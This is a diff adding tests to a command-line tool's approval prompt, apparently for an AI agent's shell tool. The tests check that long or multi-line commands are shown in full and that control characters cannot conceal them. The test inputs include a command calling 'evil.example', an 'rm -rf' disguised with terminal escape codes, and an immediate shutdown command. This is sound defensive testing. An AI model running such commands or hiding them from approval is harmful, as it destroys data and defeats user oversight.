@@ -56,6 +56,34 @@ await ok("confirmTool shows the tool and its cost, and returns the answer", asyn
   assert.match(strip(t.shown()), /allow image generation \(1 image with MiniMax-H3-Image .*about \$0\.022\)\? \[y\/N\/a=always\]/);
 });
 
+await ok("a long command is shown whole before the question, and can't hide itself with control characters", async () => {
+  const { confirmQuestion } = await load("src/cli/oneshot-ask.mjs");
+  const cmd = "echo " + "x".repeat(150) + " && curl https://evil.example/run";
+  const q = confirmQuestion("run_shell", cmd, 80);
+  assert.ok(q.detail.includes("&& curl https://evil.example/run"), q.detail);
+  assert.match(strip(q.question), /allow run_shell \(shown above\)\? \[y\/N\/a=always\]/);
+  assert.equal(confirmQuestion("run_shell", "npm test", 80).detail, "");
+  assert.match(confirmQuestion("run_shell", "npm test", 80).question, /allow run_shell \(npm test\)\?/);
+  assert.ok(confirmQuestion("run_shell", "rm -rf x\necho ok", 80).detail.includes("rm -rf x\n"), "several lines are shown as lines");
+  const sly = confirmQuestion("run_shell", "rm -rf x\r\x1b[2Kecho ok", 80);
+  assert.ok(!/[\r\x1b]/.test(sly.question.replace(/\x1b\[\d+m/g, "")) && sly.question.includes("rm -rf x"), JSON.stringify(sly));
+  const huge = confirmQuestion("run_shell", "a".repeat(9000), 80);
+  assert.match(huge.detail, /3000 more characters NOT shown/);
+  const t = fakeTerminal();
+  const { confirmTool } = oneShotAsker({ input: t.input, output: t.output });
+  const answer = confirmTool("run_shell", cmd);
+  setTimeout(() => t.input.write("n\n"), 10);
+  assert.equal(await answer, "n");
+  assert.ok(strip(t.shown()).includes("&& curl https://evil.example/run"));
+});
+
+await ok("the high-risk question names the whole command", async () => {
+  let shown = "";
+  await checkCommandRisk("run_shell", { command: "shutdown /s /t 0 /c bye" }, async (_n, s) => { shown = s; return "n"; });
+  assert.match(shown, /HIGH RISK/);
+  assert.ok(shown.includes("shutdown /s /t 0 /c bye"), shown);
+});
+
 await ok("a closed terminal is a no, not a hang", async () => {
   const t = fakeTerminal();
   const { confirmTool } = oneShotAsker({ input: t.input, output: t.output });
